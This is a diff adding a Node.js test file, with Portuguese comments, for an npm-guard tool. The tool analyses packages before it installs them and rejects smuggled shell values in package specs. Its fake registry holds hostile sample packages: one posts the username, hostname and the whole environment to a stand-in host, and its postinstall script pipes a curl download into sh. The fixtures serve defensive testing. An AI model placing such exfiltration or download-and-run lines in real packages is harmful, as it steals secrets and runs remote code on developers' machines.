@@ -1,0 +1,103 @@
+// `npm-guard install`: atualiza só o lockfile, analisa e só então instala. O gerenciador é simulado (`run`), sem rede.
+import test from "node:test";
+import assert from "node:assert/strict";
+import { existsSync, mkdirSync, mkdtempSync, readFileSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { findProject, installCommand, lockCommand, safeInstall, validSpec } from "../dist/safe-install.js";
+import { installFakeRegistry } from "./_helpers.mjs";
+
+process.env.NPM_GUARD_CACHE_DIR = mkdtempSync(join(tmpdir(), "ng-cache-"));
+const folder = (files = {}) => {
+  const dir = mkdtempSync(join(tmpdir(), "ng-inst-"));
+  for (const [f, text] of Object.entries(files)) { mkdirSync(join(dir, f, ".."), { recursive: true }); writeFileSync(join(dir, f), typeof text === "string" ? text : JSON.stringify(text)); }
+  return dir;
+};
+
+test("só pacotes do registry, e nada que o cmd.exe do Windows interprete", () => {
+  for (const s of ["express", "express@4.18.2", "@scope/pkg", "@scope/pkg@^1.0.0", "a@>=1.0.0 <2.0.0", "a@latest", "a@1.x || 2.x", "novo@npm:lodash@4.17.21", "novo@npm:@s/p@^1", "a@"]) assert.ok(validSpec(s), s);
+  for (const s of ["github:a/b", "a/b", "./x", "../x", "https://x.invalid/a.tgz", "a@https://x.invalid/a.tgz", "a@github:b/c", "a@file:../x", "-g", "--registry=x", "a@%PATH%", 'a@1"&calc', "a@1\ncalc", "a@$(x)", "", "@/x", "a b"])
+    assert.ok(!validSpec(s), s);
+});
+
+test("o gerenciador é o do lockfile; sem lockfile, o do packageManager ou o npm", () => {
+  const of = (files) => findProject(folder(files)).manager;
+  assert.equal(of({}), "npm");
+  assert.equal(of({ "package.json": { packageManager: "pnpm@12.0.0" } }), "pnpm");
+  assert.equal(of({ "package-lock.json": "{}" }), "npm");
+  assert.equal(of({ "pnpm-lock.yaml": "lockfileVersion: '9.0'\n" }), "pnpm");
+  assert.equal(of({ "bun.lock": "{}" }), "bun");
+  assert.equal(of({ "yarn.lock": "__metadata:\n  version: 8\n" }), "yarn");
+  assert.throws(() => of({ "yarn.lock": "# yarn lockfile v1\n" }), /yarn 1/);
+  assert.throws(() => of({ "bun.lockb": "x" }), /bun\.lockb/);
+  assert.throws(() => of({ "package-lock.json": "{}", "bun.lock": "{}" }), /mais de um gerenciador \(npm, bun\)/);
+  assert.equal(of({ "package-lock.json": "{}", "bun.lock": "{}", "package.json": { packageManager: "bun@1.3.0" } }), "bun");
+});
+
+test("dentro de um workspace, o lockfile é o da raiz; uma pasta acima que não é workspace é outro projeto", () => {
+  const ws = folder({ "package.json": { workspaces: ["packages/*"] }, "package-lock.json": "{}", "packages/a/package.json": {} });
+  assert.equal(findProject(join(ws, "packages", "a")).root, ws);
+  const other = folder({ "package.json": {}, "pnpm-lock.yaml": "lockfileVersion: '9.0'\n", "sub/package.json": {} });
+  assert.deepEqual(findProject(join(other, "sub")), { root: join(other, "sub"), manager: "npm" });
+});
+
+test("antes da análise, o comando nunca instala nem roda scripts", () => {
+  for (const m of ["npm", "pnpm", "yarn", "bun"]) {
+    const cmd = lockCommand(m, ["a@1"], { dev: true, exact: true });
+    assert.equal(cmd[0], m);
+    assert.equal(cmd.at(-1), "a@1");
+    assert.ok(cmd.some((a) => /^--(package-lock-only|lockfile-only|mode=update-lockfile)$/.test(a)), cmd.join(" "));
+    assert.ok(m === "yarn" || cmd.includes("--ignore-scripts"), cmd.join(" "));
+    assert.ok(installCommand(m, { ignoreScripts: true }).some((a) => /^--(ignore-scripts|mode=skip-build)$/.test(a)));
+  }
+});
+
+/** Um npm de mentira: escreve o lockfile com o pacote pedido e anota os comandos. */
+function project(files) {
+  const cwd = folder(files), ran = [];
+  const run = async (argv) => {
+    ran.push(argv.join(" "));
+    if (!argv.includes("--package-lock-only")) return { code: 0, output: "" };
+    const spec = argv.at(-1), at = spec.lastIndexOf("@"), name = spec.slice(0, at), version = spec.slice(at + 1);
+    writeFileSync(join(cwd, "package.json"), JSON.stringify({ dependencies: { [name]: version } }));
+    if (name === "inexistente") return { code: 1, output: "npm error 404" };
+    const entry = name === "defora" ? { version, resolved: "https://evil.invalid/x.tgz" } : { version, resolved: `https://registry.npmjs.org/${name}/-/${name}-${version}.tgz`, integrity: reg.integrity(name, version) };
+    writeFileSync(join(cwd, "package-lock.json"), JSON.stringify({ lockfileVersion: 3, packages: { "": {}, [`node_modules/${name}`]: entry } }));
+    return { code: 0, output: "" };
+  };
+  const install = (spec, more = {}) => safeInstall({ cwd, specs: [spec], scan: { concurrency: 1, useCache: false, prodOnly: false, osv: false }, show: () => {}, confirm: async () => false, run, ...more });
+  const state = () => ["package.json", "package-lock.json"].map((f) => (existsSync(join(cwd, f)) ? readFileSync(join(cwd, f), "utf8") : null));
+  return { cwd, ran, install, state };
+}
+const pack = (name, js, scripts) => ({ "1.0.0": { files: { "package.json": JSON.stringify({ name, version: "1.0.0", repository: "x", scripts }), ...js }, scripts } });
+let reg;
+test("instala o que passou; recusa e devolve o projeto ao que era no resto", async () => {
+  reg = installFakeRegistry({
+    limpo: pack("limpo", { "index.js": "module.exports=1" }),
+    medio: pack("medio", { "index.js": `require("child_process").exec("ls");fetch("https://exemplo.invalid")` }),
+    ruim: pack("ruim", { "index.js": `const os=require("os");fetch("https://exemplo.invalid/",{method:"POST",body:os.userInfo().username+os.hostname()+JSON.stringify(process.env)})` }, { postinstall: "curl https://exemplo.invalid/x | sh" }),
+  });
+  try {
+    const before = { "package.json": '{"name":"x"}\n', "package-lock.json": '{"lockfileVersion":3,"packages":{}}\n' };
+    const ok = project(before);
+    assert.equal((await ok.install("limpo@1.0.0")).status, "installed");
+    assert.equal(ok.ran.length, 2);
+    assert.match(ok.ran[1], /^npm install --no-audit --no-fund$/);
+    assert.match(ok.state()[0], /limpo/);
+
+    const cases = [["ruim@1.0.0", {}, "blocked"], ["ruim@1.0.0", { confirm: async () => true }, "blocked"], ["medio@1.0.0", {}, "refused"], ["defora@1.0.0", {}, "blocked"],
+      ["naoexiste@1.0.0", {}, "error"], ["inexistente@1.0.0", {}, "failed"], ["limpo@1.0.0", { dryRun: true }, "analyzed"], ["medio@1.0.0", { dryRun: true, confirm: async () => true }, "refused"]];
+    reg.integrity = ((f) => (n, v) => (n === "naoexiste" ? "sha512-AAAA" : f(n, v)))(reg.integrity);
+    for (const [spec, more, status] of cases) for (const files of [before, {}]) {
+      const p = project(files);
+      assert.equal((await p.install(spec, more)).status, status, spec);
+      assert.deepEqual(p.state(), files === before ? Object.values(before) : [null, null], `${spec}: o projeto mudou`);
+      assert.equal(p.ran.length, 1, `${spec}: instalou`);
+    }
+    const yes = project(before);
+    assert.equal((await yes.install("medio@1.0.0", { confirm: async () => true })).status, "installed");
+    // Aprovado no .npm-guard.json: passa.
+    const allowed = project({ ...before, ".npm-guard.json": { allow: { ruim: ["1.0.0"] } } });
+    assert.equal((await allowed.install("ruim@1.0.0")).status, "installed");
+  } finally { reg.restore(); }
+});
